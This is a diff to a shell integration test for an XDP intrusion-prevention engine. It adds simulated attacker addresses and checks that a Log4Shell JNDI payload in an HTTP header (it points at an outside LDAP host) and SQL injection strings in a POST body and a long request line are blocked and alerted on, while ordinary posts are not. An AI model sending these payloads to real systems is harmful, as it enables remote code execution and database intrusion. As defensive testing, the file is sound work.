@@ -31,6 +31,9 @@ SSH_GUESSER=10.202.0.2
 SSH_USER=10.202.0.3
 SSH_LUCKY=10.202.0.4
 LONG_LINE=10.202.0.5
+HEADER_ATTACKER=10.202.0.6
+BODY_ATTACKER=10.202.0.7
+PLAIN_POSTER=10.202.0.8
 WEB_PORT=8080
 SSH_PORT=2222
 API_PORT=18089
@@ -116,7 +119,7 @@ ip link set "$PEER_IF" netns "$NS"
 ip addr add "$HOST_IP/16" dev "$HOST_IF"
 ip link set "$HOST_IF" up
 ip netns exec "$NS" ip link set lo up
-for a in "$SSH_GUESSER" "$SSH_USER" "$SSH_LUCKY" "$LONG_LINE"; do ip netns exec "$NS" ip addr add "$a/16" dev "$PEER_IF"; done
+for a in "$SSH_GUESSER" "$SSH_USER" "$SSH_LUCKY" "$LONG_LINE" "$HEADER_ATTACKER" "$BODY_ATTACKER" "$PLAIN_POSTER"; do ip netns exec "$NS" ip addr add "$a/16" dev "$PEER_IF"; done
 for i in $(seq 1 120); do
     ip netns exec "$NS" ip addr add "10.202.1.$i/16" dev "$PEER_IF"
     ip netns exec "$NS" ip addr add "10.202.2.$i/16" dev "$PEER_IF"
@@ -190,7 +193,7 @@ chown "$RUN_AS" "$WORK/db" "$WORK/state"
 cp -r config "$WORK/config"
 export XDP_ENGINE_SOCKET=$WORK/control.sock
 ./build/engine "$HOST_IF" --enforce --user "$RUN_AS" --auth-log "$WORK/auth.log" --access-log "$WORK/access.log" \
-    --inline-check "$WORK/inline.sock" --config-dir "$WORK/config" --db "$WORK/db/engine.db" --state-dir "$WORK/state" \
+    --inline-check "$WORK/inline.sock" --inline-user nobody --config-dir "$WORK/config" --db "$WORK/db/engine.db" --state-dir "$WORK/state" \
     </dev/null >"$WORK/engine.log" 2>&1 &
 ENGINE_PID=$!
 BG_PIDS+=("$ENGINE_PID")
@@ -242,6 +245,27 @@ else
     fail "$first_sqli still reaches nginx"
 fi
 if web_ok 10.202.2.1; then pass "an ordinary client still reaches nginx"; else fail "10.202.2.1 can't reach nginx"; fi
+
+echo "== 2b. headers and bodies"
+curl_from() { ip netns exec "$NS" curl -s -o /dev/null -w '%{http_code}' -m 3 --interface "$@"; }
+# shellcheck disable=SC2016  # the ${jndi:...} is the attack, sent as written
+code=$(curl_from "$HEADER_ATTACKER" -H 'X-Api-Version: ${jndi:ldap://203.0.113.9/a}' "http://$HOST_IP:$WEB_PORT/" || true)
+# 403, or 000 when the block lands first and the engine resets the
+# connection before nginx's answer gets out: either way the app never saw it.
+if [[ $code == 403 || $code == 000 ]]; then
+    pass "Log4Shell in a header is stopped before reaching the app ($code)"
+else
+    fail "Log4Shell in a header got $code"
+fi
+if wait_for 5 has_alert HTTP_JNDI "$HEADER_ATTACKER"; then pass "and its sender is blocked"; else fail "header attacker: $(alerts_for "$HEADER_ATTACKER")"; fi
+curl_from "$BODY_ATTACKER" --data "user=admin&pass=x' OR '1'='1' --" "http://$HOST_IP:$WEB_PORT/index.html" >/dev/null || true
+if wait_for 5 has_alert HTTP_SQLI "$BODY_ATTACKER"; then pass "SQL injection in a POST body is caught"; else fail "body attacker: $(alerts_for "$BODY_ATTACKER")"; fi
+for i in 1 2 3; do
+    curl_from "$PLAIN_POSTER" --data "name=O'Brien&comment=select the best one from the list, or both&n=$i" \
+        -b 'session=abc123; theme=dark' "http://$HOST_IP:$WEB_PORT/index.html" >/dev/null || true
+done
+sleep 2
+if [[ -z $(alerts_for "$PLAIN_POSTER") ]]; then pass "ordinary posts with cookies raise nothing"; else fail "ordinary posts raised: $(alerts_for "$PLAIN_POSTER")"; fi
 
 echo "== 3. a 20 KB request line"
 long="/item?pad=$(head -c 20000 /dev/zero | tr '\0' 'a')&id=1'+OR+'1'='1"
